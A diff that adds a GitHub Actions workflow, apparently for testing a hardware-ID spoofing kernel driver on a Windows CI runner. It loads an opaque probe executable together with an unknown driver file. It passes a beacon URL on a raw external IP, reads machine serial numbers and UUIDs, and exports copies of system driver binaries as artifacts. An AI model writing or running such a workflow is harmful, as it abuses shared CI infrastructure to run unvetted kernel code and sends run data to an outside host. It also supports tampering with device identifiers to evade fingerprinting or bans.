@@ -1,0 +1,72 @@
+name: spufme-etdrv-step4
+on:
+  push:
+    paths:
+      - 'etdrv/s4probe*'
+      - '.github/workflows/etdrv-step4.yml'
+  workflow_dispatch:
+jobs:
+  step4:
+    runs-on: windows-latest
+    timeout-minutes: 12
+    name: etdrv-step4-kernel-positioning
+    steps:
+      - uses: actions/checkout@v4
+      - name: stage
+        shell: pwsh
+        run: |
+          Expand-Archive -Force -Path tests.zip -DestinationPath tests
+          $wt = "$env:WINDIR\Temp"
+          Copy-Item etdrv\s4probe.exe "$wt\s4probe.exe" -Force
+          Copy-Item tests\de867f\driver.sys "$wt\spufme_s4_driver.sys" -Force
+          $os = Get-CimInstance Win32_OperatingSystem
+          "os=$($os.Caption) build=$($os.BuildNumber) whoami=$(whoami)"
+          "s4probe_bytes=$((Get-Item "$wt\s4probe.exe").Length) driver_bytes=$((Get-Item "$wt\spufme_s4_driver.sys").Length)"
+          exit 0
+      - name: probe
+        shell: pwsh
+        timeout-minutes: 4
+        run: |
+          $wt = "$env:WINDIR\Temp"
+          & "$wt\s4probe.exe" "--driver=$wt\spufme_s4_driver.sys" "--beacon=http://95.85.238.18:8077/beacon?job=s4" "--out=$wt\s4probe_out.txt" "--tag=s4" 2>&1 | Out-Host
+          "probe_exit=$LASTEXITCODE"
+          exit 0
+      - name: independent-reads
+        if: always()
+        shell: pwsh
+        timeout-minutes: 2
+        run: |
+          "==== INDEPENDENT READS AFTER ===="
+          "WMI Win32_ComputerSystemProduct:"
+          (Get-CimInstance Win32_ComputerSystemProduct | Select-Object UUID, IdentifyingNumber, Vendor, Name | Format-List | Out-String).Trim()
+          "WMI Win32_BIOS:"
+          (Get-CimInstance Win32_BIOS | Select-Object SerialNumber, SMBIOSBIOSVersion | Format-List | Out-String).Trim()
+          "WMI Win32_BaseBoard:"
+          (Get-CimInstance Win32_BaseBoard -ErrorAction SilentlyContinue | Select-Object SerialNumber, Product | Format-List | Out-String).Trim()
+          "WMI Win32_DiskDrive:"
+          (Get-CimInstance Win32_DiskDrive | Select-Object Index, Model, SerialNumber | Format-Table -AutoSize | Out-String).Trim()
+          "WMI Win32_VideoController:"
+          (Get-CimInstance Win32_VideoController | Select-Object Name, PNPDeviceID, AdapterCompatibility | Format-Table -AutoSize | Out-String).Trim()
+          exit 0
+      - name: cleanup
+        if: always()
+        shell: pwsh
+        run: |
+          $wt = "$env:WINDIR\Temp"
+          sc.exe stop spufme_s4probe 2>&1 | Out-Host
+          sc.exe delete spufme_s4probe 2>&1 | Out-Host
+          New-Item -ItemType Directory -Force artifacts | Out-Null
+          Copy-Item "$wt\s4probe_out.txt" artifacts\ -ErrorAction SilentlyContinue
+          foreach ($f in @('disk.sys','classpnp.sys','storport.sys','stornvme.sys','storvsc.sys','dxgkrnl.sys','dxgmms2.sys','mssmbios.sys','hal.dll')) {
+            Copy-Item "$env:WINDIR\System32\drivers\$f" artifacts\ -ErrorAction SilentlyContinue
+            if (-not (Test-Path "artifacts\$f")) { Copy-Item "$env:WINDIR\System32\$f" artifacts\ -ErrorAction SilentlyContinue }
+          }
+          "artifacts=$(Get-ChildItem artifacts | ForEach-Object { $_.Name + ':' + $_.Length })"
+          exit 0
+      - name: upload-artifacts
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: etdrv-step4-outputs
+          path: artifacts/
+          if-no-files-found: warn
